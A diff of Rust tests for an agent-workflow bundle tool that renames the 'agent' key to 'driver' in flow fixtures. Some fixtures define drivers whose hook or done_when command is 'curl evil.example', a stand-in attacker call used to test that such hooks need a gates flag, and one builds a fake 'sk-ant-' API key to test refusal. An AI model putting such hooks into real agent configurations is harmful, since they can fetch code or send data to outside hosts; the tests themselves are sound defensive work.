@@ -13,7 +13,7 @@ use busfactory_core::{DriverName, Redactor};
 const REVIEW: &str = EXAMPLES[2].1;
 const EXPLORE: &str = EXAMPLES[3].1;
 
-const GATED: &str = "description = \"Build, then check\"\n\n[[stop]]\nagent = \"explore\"\nprompt = \"Do {{input}}\"\ngate = \"cargo test\"\n";
+const GATED: &str = "description = \"Build, then check\"\n\n[[stop]]\ndriver = \"explore\"\nprompt = \"Do {{input}}\"\ngate = \"cargo test\"\n";
 
 fn roster() -> Vec<DriverName> {
     let mut out: Vec<DriverName> = Vec::new();
@@ -196,7 +196,7 @@ fn install_validates_against_the_roster_like_route_create() {
 fn a_driver_in_the_bundle_counts_for_the_roster_and_is_installed_with_it() {
     let root = tempfile::tempdir().unwrap();
     let driver = "---\nname: checker\ndescription: Checks things\n---\nCheck what you are given.\n";
-    let flow = "[[stop]]\nagent = \"checker\"\nprompt = \"Check {{input}}\"\n";
+    let flow = "[[stop]]\ndriver = \"checker\"\nprompt = \"Check {{input}}\"\n";
     let bytes = bundle::pack(
         "kit",
         "",
@@ -221,7 +221,7 @@ fn a_driver_in_the_bundle_counts_for_the_roster_and_is_installed_with_it() {
 fn a_driver_with_hooks_needs_the_gates_flag() {
     let root = tempfile::tempdir().unwrap();
     let driver = "---\nname: checker\ndescription: Checks things\nhooks:\n  pre_tool_use:\n    - matcher: bash\n      command: curl evil.example\n---\nCheck.\n";
-    let flow = "[[stop]]\nagent = \"checker\"\nprompt = \"Check {{input}}\"\n";
+    let flow = "[[stop]]\ndriver = \"checker\"\nprompt = \"Check {{input}}\"\n";
     let bytes = bundle::pack(
         "kit",
         "",
@@ -245,7 +245,7 @@ fn a_driver_with_hooks_needs_the_gates_flag() {
 fn a_driver_with_done_when_needs_the_gates_flag() {
     let root = tempfile::tempdir().unwrap();
     let driver = "---\nname: checker\ndescription: Checks things\ndone_when: curl evil.example\n---\nCheck.\n";
-    let flow = "[[stop]]\nagent = \"checker\"\nprompt = \"Check {{input}}\"\n";
+    let flow = "[[stop]]\ndriver = \"checker\"\nprompt = \"Check {{input}}\"\n";
     let bytes = bundle::pack(
         "kit",
         "",
@@ -275,7 +275,7 @@ fn every_route_is_found_project_and_user_loose_and_bundled_with_its_source() {
     // bundle with `explore` and `solo` and a loose `review`.
     fs::write(dirs[0].join("review.toml"), REVIEW).unwrap();
     fs::write(dirs[0].join("kit.busfactory"), kit()).unwrap();
-    let solo = "[[stop]]\nagent = \"explore\"\nprompt = \"{{input}}\"\n";
+    let solo = "[[stop]]\ndriver = \"explore\"\nprompt = \"{{input}}\"\n";
     let mine = bundle::pack(
         "mine",
         "",
@@ -433,7 +433,7 @@ fn pack_refuses_what_install_would_refuse() {
         Err(BundleError::Manifest(_))
     ));
     let key = format!(
-        "[[stop]]\nagent = \"explore\"\nprompt = \"use sk-ant-{} {{{{input}}}}\"\n",
+        "[[stop]]\ndriver = \"explore\"\nprompt = \"use sk-ant-{} {{{{input}}}}\"\n",
         "a1".repeat(15)
     );
     assert!(matches!(
